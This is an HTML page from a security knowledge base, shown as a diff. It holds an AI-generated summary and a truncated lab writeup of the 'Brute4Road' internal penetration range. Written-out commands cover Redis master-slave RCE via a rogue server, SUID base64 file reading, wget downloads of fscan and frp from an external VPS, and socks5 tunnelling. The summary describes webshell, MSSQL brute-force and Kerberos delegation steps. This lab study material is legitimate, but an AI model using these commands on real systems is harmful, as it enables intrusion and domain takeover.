@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>内网渗透靶场之春秋云镜-Brute4Road【详细解析】 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>内网渗透靶场之春秋云镜-Brute4Road【详细解析】</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-27
+ · 作者：不梦君 · <a href="https://xz.aliyun.com/news/92042" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+该文章并非真实攻击事件报道，而是针对春秋云镜在线靶场&#34;Brute4Road&#34;场景的完整内网渗透实战解析（Writeup），原始标签为&#34;渗透测试&#34;。文章以红队视角完整记录了从外围打点、获取初始立足点、双平台权限提升、内网横向移动到最终通过约束性委派攻击接管域控的全链路攻击过程，其中横向移动与权限提升是贯穿全文的核心技术主题，与主机安全标签库高度匹配。
+
+【攻击链时间线（攻击路径）】
+1. 信息搜集：使用 nmap/fscan 对靶标进行端口与服务扫描，发现 FTP 匿名登录（无有效内容）及 Redis 6379 未授权访问漏洞；
+2. 初始立足点：利用 Redis 主从复制 RCE（redis-rogue-server）获取 webserver（172.22.2.7）的 shell，并建立伪终端；
+3. Linux 权限提升：通过 find 查找 SUID（-perm -4000）程序，利用 base64 的 SUID 权限读取 /home/redis/flag/flag01（Flag1）；
+4. 隧道搭建：wget 传输 fscan/frp 等工具至跳板机，搭建 frp socks5 反向代理（后因不稳定更换为 gost 正向代理），打通内网流量通道；
+5. 内网横向扫描：fscan 扫描 172.22.2.0/24 网段，识别出 5 台存活主机：DC（172.22.2.3）、本机（172.22.2.7）、MSSQLSERVER（172.22.2.16）、WordPress 站点（172.22.2.18）、CLIENT01（172.22.2.34）；
+6. 横向移动至 WordPress：利用 wpcargo 插件漏洞（CVE-2021-25003）写入 webshell.php，蚁剑（CMDLINUX 模式）连接 getshell，读取 wp-config.php 获取数据库凭据，连接数据库获取 Flag2 并留存密码字典；
+7. 横向移动至 MSSQL：使用密码字典爆破 sa 账户（密码 ElGNkOiC），通过 MDUT 工具连接并激活 CLR 组件执行命令；
+8. Windows 权限提升：上传甜土豆提权至 SYSTEM，创建 jay17 用户并加入管理员组，通过 RDP 远程桌面登录获取 Flag3；
+9. 域信息搜集：利用 BloodHound/SharpHound 与 AdFind 收集域信息，发现 MSSQLSERVER 配置了到 DC LDAP/CIFS 服务的约束性委派；
+10. 域控攻击：mimikatz 抓取 MSSQLSERVER$ 机器账户 NTLM 哈希，Rubeus 申请 TGT 票据，通过 S4U 协议伪造高权限 ST 服务票据，最终拿下域控（Flag4）。
+
+【攻击原理】
+- Redis 主从复制 RCE：利用 Redis 未授权访问，攻击者将恶意服务器伪装为 master 节点，目标 Redis 同步恶意 .so 模块并通过 MODULE LOAD 加载，实现任意命令执行；
+- SUID 提权：base64 二进制具有 SUID 权限，执行时以文件属主身份运行，可读取当前用户无权限访问的文件（仅能读取，不能直接执行提权 shell）；
+- WordPress wpcargo 插件漏洞（CVE-2021-25003）：插件存在未授权漏洞，可写入 webshell 实现远程代码执行；
+- 凭据复用与口令爆破：域内主机/用户密码存在重合，利用已获取的密码字典对 MSSQL sa 账户爆破，实现横向移动；
+- 甜土豆提权：Windows 本地提权漏洞利用组合（土豆家族），从 mssqlserver 低权限服务账户提权至 SYSTEM；
+- 约束性委派攻击：MSSQLSERVER$ 账户被配置为可委派到 DC 的 LDAP/CIFS 服务，攻击者通过 S4U2Self/S4U2Proxy 扩展协议，以机器账户哈希申请 TGT 并伪造访问 DC 高权限服务的 ST 票据，实现无口令接管域控。
+
+【攻击详情】
+文章详细给出了各阶段的具体命令与操作细节：nmap/fscan 扫描参数、redis-rogue-server 的 rhost/lhost 配置、frp 的 toml 配置文件（socks5 代理端口 8000/10000）、Proxifier 全局代理规则（目标主机 172.22.2.*）、wpcargo 漏洞利用脚本生成 webshell 路径、fscan 的 mssql 爆破命令（-m mssql -pwdf pwd.txt）、MDUT 激活 CLR 大文件上传、甜土豆执行命令格式、Rubeus 编译时需将 TargetFrameworkVersion 从 v3.5 修改为 v4.8 以适配靶机 .NET 4.8 环境等，是一份完整的可复现攻击手册。
+
+【攻击特征】
+- 完整 Kill Chain 链路：初始访问→权限提升→凭据获取→横向移动→域控接管，是典型的 AD 域渗透路径；
+- 双平台权限提升：Linux 侧利用 SUID base64，Windows 侧利用甜土豆，体现跨平台提权能力；
+- 横向移动手段多样化：代理隧道（frp/gost）、口令爆破、Web 漏洞利用、数据库服务利用、Kerberos 委派攻击层层递进；
+- 工具链特征明显：nmap、fscan、redis-rogue-server、frp/gost、蚁剑、MDUT、SweetPotato、mimikatz、Rubeus、BloodHound/SharpHound、AdFind；
+- 具备持久化性质动作：创建 jay17 本地管理员账户并加入管理组（兼具远程访问与权限维持性质）；
+- 靶场环境特征：目标为春秋云镜模拟的 xiaorang.lab 域环境，包含 CentOS webserver、Windows Server 2016 域控/MSSQL 服务器、WordPress 站点及域成员主机。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:06:07</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">根据自己打的情况再详细写攻击流程
+借鉴了这两位师傅的文章，有些我为了省事没有截图直接使用两位师傅插图
+https://blog.csdn.net/Jayjay___/article/details/141405315
+https://xz.aliyun.com/news/13105
+Flag1
+信息搜集
+搜集靶标信息，有两种可行的方式，nmap或fscan
+nmap是一款非常强大的主机发现和端口扫描工具，而且nmap运用自带的脚本，还能完成漏洞检测，同时支持多平台。
+nmap -p 21,22,80,443,8080,6379,3306,5432,5000,8081,9000,27017,27018 -sCV -oN nmap_detailed_scan_Jay17.txt 【IP】
+fscan是一款用go语言编写的开源工具，一款内网综合扫描工具，方便一键自动化、全方位漏扫扫描。该工具支持主机存活探测、端口扫描、常见服务的爆破、ms17010、redis 批量写公钥、计划任务反弹 shell、读取 win 网卡信息、web 指纹识别、web 漏洞扫描、netbios 探测、域控识别等功能。
+fscan.exe -h 【IP】
+发现有个ftp匿名登录，但是只有一个空的pub文件夹，没啥用。
+同时发现开放6379有redis的未授权，重点看redis。
+Redis 主从复制RCE
+在内网中很容易遇见
+Redis未授权漏洞
+redis 版本是 5.0.12，虽然版本大于5.0.5（有可能扫出来是错的），分析后发现应该是打 Redis 主从复制RCE
+注：redis主从RCE打多了会出现redis瘫痪的情况，所以不到万不得已，尽量不要打主从
+参考文章：
+https://www.freebuf.com/articles/web/249238.html
+https://keanes.blog.csdn.net/article/details/127753716
+工具：
+https://github.com/n0b0dyCN/redis-rogue-server
+用vps跑
+python3 redis-rogue-server.py --rhost 【Target-IP】 --lhost 【VPS-IP】 --lport 21002
+注意选择r和填写ip和监听的port
+拿到shell之后输入下面的命令，创建一个伪终端。
+python -c &#39;import pty; pty.spawn(&#34;/bin/bash&#34;)&#39;
+为什么要建立伪终端呢，主要是tty的原因，tty有什么用可以看这篇文章：
+Polar 这又是一个上传_polar 自由的文件上传系统-CSDN博客
+伪终端建不建对这题影响不大，是个习惯。
+此外，使用 msf 也可以打 Redis 主从复制RCE。
+在
+/home/redis/flag
+目录下发现了flag，但是没有权限读取，要提权
+Base64提权
+首先是提权起手式，查找具备suid权限的命令：
+find / -user root -perm -4000 -print 2&gt;/dev/null
+利用 base64进行 suid 提权（这种提权只能读取文件）
+base64 &#34;/home/redis/flag/flag01&#34; | base64 --decode
+Flag2
+在自己的vps起一个web服务（可以用python），然后我们将要用到的工具wget传过去（fscan（漏洞扫描）、frp（流量代理，后来因为不稳定换成了gost或
+vemon代理都是可以的
+）、wpscan（wordpress漏洞扫描，kali自带）
+服务器执行命令：
+python3 -m http.server 9023
+刚刚getshell的那台主机（Redis）作为我们的跳板机。
+此时先fscan扫一下，会发现有
+wordpress插件有洞，接下来利用
+再把代理挂上，简单配置一下
+内网穿透frp下载安装及配置（自动化测试报告利器）-CSDN博客
+frp内网穿透_frp下载-CSDN博客
+代理服务器客户端Proxifier使用教程 Proxifier图文设置 - DoubleLi - 博客园 (cnblogs.com)
+frpc.toml
+serverAddr = &#34;1xx.xx.xx.xx&#34;
+serverPort = 7002
+
+[[proxies]]
+name = &#34;socks5&#34;
+type = &#34;tcp&#34;
+remotePort = 8000
+[proxies.plugin]
+type = &#34;socks5&#34;
+frps.toml
+bindPort = 7002
+跳板机（Redis服务所在主机）执行命令：
+cd /tmp
+
+wget http://124.71.147.99:9023/frp/frpc
+wget http://124.71.147.99:9023/frp/frpc.ini
+wget http://124.71.147.99:9023/fscan
+
+ls
+
+chmod 777 fscan
+chmod 777 frpc
+chmod 777 frpc.ini
+服务器（服务端，所以是frps）上开frp服务端监听
+./frps -c frps.toml
+这里是因为使用的是frp最新版本，使用的是toml配置文件，命令使用我的，图片我没有截图
+靶机（客户端，所以是frpc）开frp
+./frpc -c frpc.toml
+Proxifier左上角配置文件-&gt;代理服务器-添加
+设置一下代理为我的VPS
+124.71.147.99
+。这里的端口是frpc.ini里面配置的socks5端口，也就是10000
+配置一下代理规则，主要是：动作换成socks5，目标主机换成172.22.2.*
+这是全局代理，配置好后就不用在工具里配置代理
+在物理机浏览器访问内网地址（在后文内网扫描步骤得到的），代理成功！
+frp（反向代理）有点不稳定（后面远控靶机windows经常掉）
+我使用的时候frp也挺稳定的
+或者使用gost（正向代理）进行代理。
+redis服务所在的主机已经getshell了，传好文件设置好777权限后，执行以下命令：
+./gost -L=:10001 &amp;
+直接代理到靶机（比frp省了一个VPS的步骤）
+内网扫描
+内网渗透主要是基于前期外围打点getshell的webserver，通过收集webserver上的信息，然后对其他内网主机进行口令上的攻击，当然也有一些基于漏洞的攻击。同一域内的主机不计其数，域用户不计其数，为了便于记忆和管理，域成员的密码很多都会有重合。当我们拿到某个域成员的密码，就可以利用它把口子越撕越大，不断丰富我们的密码字典，然后不断地对域内主机进行爆破，直至拿下DC（域控）。
+如果你是第一次接触内网渗透，以下的文章可能可以帮助你理解基本概念：
+浅谈内网渗透基础知识（一） - FreeBuf网络安全行业门户
+如何从零构建对内网穿透的理解-CSDN博客
+手把手教你如何进行内网渗透-CSDN博客
+内网渗透初探(一) | 小白简单学习内网渗透 - 先知社区 (aliyun.com)
+Vulnstack（一）
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
